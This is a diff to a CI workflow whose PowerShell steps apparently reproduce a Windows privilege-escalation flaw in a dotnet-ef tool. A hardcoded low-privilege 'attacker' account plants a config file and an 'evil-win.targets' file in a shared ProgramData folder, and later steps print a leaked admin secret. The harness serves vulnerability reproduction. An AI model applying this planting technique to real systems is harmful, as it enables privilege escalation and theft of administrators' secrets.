@@ -125,26 +125,16 @@ jobs:
           $ErrorActionPreference = 'Stop'
           $user = 'v4e312attacker'
           $pass = 'J7v#Quartz!Lumen-4821'
-          $task = 'V4E312AttackerTask'
           function Invoke-AsAttacker([string]$script) {
-            $tr = "powershell.exe -NoProfile -ExecutionPolicy Bypass -File `"$script`""
-            & schtasks.exe /Create /TN $task /TR $tr /SC ONCE /ST 23:59 /RU $user /RP $pass /F | Out-Null
-            & schtasks.exe /Run /TN $task | Out-Null
-            Start-Sleep -Seconds 8
-            & schtasks.exe /Delete /TN $task /F | Out-Null
+            $cred = New-Object System.Management.Automation.PSCredential($user, (ConvertTo-SecureString $pass -AsPlainText -Force))
+            Start-Process -FilePath 'powershell.exe' -Credential $cred -ArgumentList @('-NoProfile','-ExecutionPolicy','Bypass','-File',$script) -Wait -WindowStyle Hidden
           }
+          Remove-Item 'C:\ProgramData\v4e312\.config\dotnet-ef.json','C:\ProgramData\v4e312\evil-win.targets','C:\ProgramData\v4e312\out\attacker-probe.txt' -Force -ErrorAction SilentlyContinue
           Invoke-AsAttacker 'C:\ProgramData\v4e312\attacker-write.ps1'
-          if (-not (Test-Path 'C:\ProgramData\v4e312\.config\dotnet-ef.json')) {
-            Write-Output 'SCHEDULED_TASK_WRITE_FAILED_FALLBACK'
-            $cred = New-Object System.Management.Automation.PSCredential($user, (ConvertTo-SecureString $pass -AsPlainText -Force))
-            Start-Process -FilePath 'powershell.exe' -Credential $cred -ArgumentList @('-NoProfile','-ExecutionPolicy','Bypass','-File','C:\ProgramData\v4e312\attacker-write.ps1') -Wait -WindowStyle Hidden
-          }
+          if (-not (Test-Path 'C:\ProgramData\v4e312\.config\dotnet-ef.json')) { throw 'attacker write failed' }
+          if (-not (Test-Path 'C:\ProgramData\v4e312\evil-win.targets')) { throw 'attacker target write failed' }
           Invoke-AsAttacker 'C:\ProgramData\v4e312\attacker-probe.ps1'
-          if (-not (Test-Path 'C:\ProgramData\v4e312\out\attacker-probe.txt')) {
-            Write-Output 'SCHEDULED_TASK_PROBE_FAILED_FALLBACK'
-            $cred = New-Object System.Management.Automation.PSCredential($user, (ConvertTo-SecureString $pass -AsPlainText -Force))
-            Start-Process -FilePath 'powershell.exe' -Credential $cred -ArgumentList @('-NoProfile','-ExecutionPolicy','Bypass','-File','C:\ProgramData\v4e312\attacker-probe.ps1') -Wait -WindowStyle Hidden
-          }
+          if (-not (Test-Path 'C:\ProgramData\v4e312\out\attacker-probe.txt')) { throw 'attacker probe failed' }
           foreach ($p in @('C:\ProgramData\v4e312\.config\dotnet-ef.json','C:\ProgramData\v4e312\evil-win.targets')) {
             Get-Item $p | Select-Object FullName,Length
             (Get-Acl $p).Owner
@@ -165,7 +155,7 @@ jobs:
           Write-Output "WINDOWS_MARKER=$(Get-Content 'C:\ProgramData\v4e312\out\marker.txt')"
           Write-Output "WINDOWS_WHOAMI=$(Get-Content 'C:\ProgramData\v4e312\out\whoami.txt')"
           Write-Output "WINDOWS_LEAK=$(Get-Content 'C:\ProgramData\v4e312\out\leaked-admin-secret.txt')"
-          (Get-Item 'C:\ProgramData\v4e312\out\leaked-admin-secret.txt').GetAccessControl().Owner
+          Get-Acl 'C:\ProgramData\v4e312\out\leaked-admin-secret.txt' | Select-Object -ExpandProperty Owner
           $id = [Security.Principal.WindowsIdentity]::GetCurrent()
           Write-Output "WINDOWS_WORKFLOW_IDENTITY=$($id.Name)"
           $principal = New-Object Security.Principal.WindowsPrincipal($id)
@@ -177,12 +167,10 @@ jobs:
           $ErrorActionPreference = 'Stop'
           $user = 'v4e312attacker'
           $pass = 'J7v#Quartz!Lumen-4821'
-          $task = 'V4E312AttackerTask'
-          $tr = 'powershell.exe -NoProfile -ExecutionPolicy Bypass -File "C:\ProgramData\v4e312\attacker-probe.ps1"'
-          & schtasks.exe /Create /TN $task /TR $tr /SC ONCE /ST 23:59 /RU $user /RP $pass /F | Out-Null
-          & schtasks.exe /Run /TN $task | Out-Null
-          Start-Sleep -Seconds 8
-          & schtasks.exe /Delete /TN $task /F | Out-Null
+          $cred = New-Object System.Management.Automation.PSCredential($user, (ConvertTo-SecureString $pass -AsPlainText -Force))
+          Remove-Item 'C:\ProgramData\v4e312\out\attacker-probe.txt' -Force -ErrorAction SilentlyContinue
+          Start-Process -FilePath 'powershell.exe' -Credential $cred -ArgumentList @('-NoProfile','-ExecutionPolicy','Bypass','-File','C:\ProgramData\v4e312\attacker-probe.ps1') -Wait -WindowStyle Hidden
+          if (-not (Test-Path 'C:\ProgramData\v4e312\out\attacker-probe.txt')) { throw 'attacker probe failed' }
           Write-Output 'ATTACKER_PROBE_AFTER:'
           Get-Content 'C:\ProgramData\v4e312\out\attacker-probe.txt'
           $v = Get-Content 'C:\ProgramData\v4e312\out\attacker-probe.txt' -Raw
@@ -197,12 +185,9 @@ jobs:
           $ErrorActionPreference = 'Stop'
           $user = 'v4e312attacker'
           $pass = 'J7v#Quartz!Lumen-4821'
-          $task = 'V4E312AttackerTask'
-          $tr = 'powershell.exe -NoProfile -ExecutionPolicy Bypass -File "C:\ProgramData\v4e312\attacker-remove.ps1"'
-          & schtasks.exe /Create /TN $task /TR $tr /SC ONCE /ST 23:59 /RU $user /RP $pass /F | Out-Null
-          & schtasks.exe /Run /TN $task | Out-Null
-          Start-Sleep -Seconds 6
-          & schtasks.exe /Delete /TN $task /F | Out-Null
+          $cred = New-Object System.Management.Automation.PSCredential($user, (ConvertTo-SecureString $pass -AsPlainText -Force))
+          Start-Process -FilePath 'powershell.exe' -Credential $cred -ArgumentList @('-NoProfile','-ExecutionPolicy','Bypass','-File','C:\ProgramData\v4e312\attacker-remove.ps1') -Wait -WindowStyle Hidden
+          if (Test-Path 'C:\ProgramData\v4e312\.config\dotnet-ef.json') { throw 'config still present after attacker removal' }
           Remove-Item 'C:\ProgramData\v4e312\out\*' -Force -ErrorAction SilentlyContinue
           Set-Location 'C:\ProgramData\v4e312\victim\repo'
           & 'C:\v4e312-tool\dotnet-ef.exe' dbcontext list --no-build
